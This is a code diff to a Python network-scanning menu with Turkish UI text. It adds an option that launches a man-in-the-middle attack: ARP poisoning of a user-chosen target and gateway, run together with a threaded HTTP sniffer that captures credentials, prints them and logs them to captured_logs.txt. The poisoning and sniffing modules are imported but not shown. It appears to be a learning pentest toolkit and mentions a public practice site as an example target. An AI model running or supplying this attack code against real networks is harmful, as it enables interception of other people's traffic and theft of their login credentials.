@@ -3,6 +3,9 @@ from network_scanner import Scan
 from detect_os import os_detect_with_ttl
 from port_scanner import port_scan_menu
 from banner_grabber import banner_grab_menu
+from sniffer import HTTPSniffer
+from arp_poison import ARPPoison
+import threading
 import os
 
 def scan(dest_ip):
@@ -88,6 +91,66 @@ def combined_scan_menu():
     os.system("python3 combined_scan.py")
 
 
+# ============= MITM SALDIRISI MENÜSÜ =============
+def mitm_attack_menu():
+    """MITM saldırısını başlat"""
+    print("\n" + "=" * 50)
+    print("       MITM SALDIRISI MODÜLÜ")
+    print("=" * 50)
+    print("[!] Bu modül ARP poisoning ile hedefin trafiğini dinler")
+    print("[!] Hedef cihazın HTTP trafiğindeki şifreleri yakalar")
+    print("-" * 50)
+    
+    target = input("\n[?] Hedef IP adresi: ")
+    if not target.strip():
+        print("[!] Geçersiz IP!")
+        return
+    
+    gateway = input("[?] Gateway IP adresi (örn: 192.168.1.1): ")
+    if not gateway.strip():
+        print("[!] Geçersiz gateway!")
+        return
+    
+    print("\n[+] MITM saldırısı başlatılıyor...")
+    print("[!] Bu işlem root yetkisi gerektirir!")
+    
+    # ARP poisoning ve Sniffer nesnelerini oluştur
+    poisoner = ARPPoison()
+    sniffer = HTTPSniffer()
+    
+    # Sniffer'ı ayrı bir thread'de başlat
+    sniff_thread = threading.Thread(target=sniffer.start, daemon=True)
+    sniff_thread.start()
+    
+    # ARP poisoning'i başlat
+    poisoner.start(target, gateway)
+    
+    print("\n" + "=" * 50)
+    print("       MITM AKTİF - DİNLEMEDE")
+    print("=" * 50)
+    print("[!] Hedef cihazda HTTP kullanan bir siteye giriş yapın")
+    print("[!] Örnek: http://testphp.vulnweb.com/login.php")
+    print("[!] Yakalanan şifreler ekranda görünecek")
+    print("[!] Log dosyası: captured_logs.txt")
+    print("\n[!] Durdurmak için Enter'a basın...")
+    
+    input()
+    
+    # Saldırıyı durdur
+    print("\n[+] MITM saldırısı durduruluyor...")
+    poisoner.stop()
+    sniffer.stop()
+    
+    # Yakalanan verileri göster
+    captured = sniffer.get_captured_data()
+    if captured:
+        print(f"\n[+] Toplam {len(captured)} credential yakalandı!")
+        for c in captured:
+            print(f"    - {c}")
+    else:
+        print("\n[!] Hiç credential yakalanamadı.")
+
+
 def ana_menu():
     """Ana menü"""
     while True:
@@ -100,7 +163,8 @@ def ana_menu():
         print("4. Port Tarama (Hızlı)")
         print("5. Banner Grabber")
         print("6. AÇık Port + Banner Grabber")
-        print("7. Çıkış")
+        print("7. MITM Saldırısı (ARP Poisoning + Sniffer)") 
+        print("8. Çıkış")
         print("-" * 50)
         
         try:
@@ -144,7 +208,10 @@ def ana_menu():
             case 6:
                 combined_scan_menu()
 
-            case 7:
+            case 7:                           
+                mitm_attack_menu()
+
+            case 8:
                 print("\n[+] Programdan çıkılıyor...")
                 break
             
